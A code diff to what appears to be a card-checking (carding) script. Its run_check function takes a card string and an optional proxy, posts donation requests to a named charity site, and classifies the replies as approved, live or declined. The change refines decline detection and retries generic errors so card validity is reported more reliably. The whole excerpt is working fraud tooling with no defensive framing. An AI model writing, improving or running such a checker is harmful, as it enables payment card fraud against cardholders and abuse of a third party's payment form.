@@ -432,10 +432,6 @@ def run_check(card_str: str, proxy: str | None = None) -> dict:
         }
         response = session.post('https://rec-safe.com/donate/', headers=headers, data=data, timeout=45)
         donate_message, processor_code, donate_result = parse_donate_response(response)
-        if donate_result == 'error' and not processor_code:
-            # Site's generic flash has no processor code; keep response shape
-            # consistent for every decline.
-            processor_code = 'GENERIC_DECLINE'
         elapsed = round((time.perf_counter() - t0) * 1000)
         return {
             'status': 'ok',
@@ -485,7 +481,9 @@ def classify(result: dict | None) -> str:
     if any(h in low for h in _LIVE_HINTS):
         return 'approved'
     if flag == 'error':
-        return 'declined'
+        # Only a processor-generated code is a real decline verdict. A generic
+        # site flash has no code and is retried instead of shown as a result.
+        return 'declined' if code else 'error'
     if any(h in low for h in _DECLINE_HINTS):
         return 'declined'
     if any(h in low for h in _SUCCESS_HINTS):
@@ -497,6 +495,9 @@ def classify(result: dict | None) -> str:
 
 def should_retry(result: dict | None) -> bool:
     if not isinstance(result, dict):
+        return True
+    flag = str(result.get('result') or '').lower()
+    if flag in ('error', 'unknown') and not str(result.get('code') or '').strip():
         return True
     try:
         http = int(result.get('http') or 0)
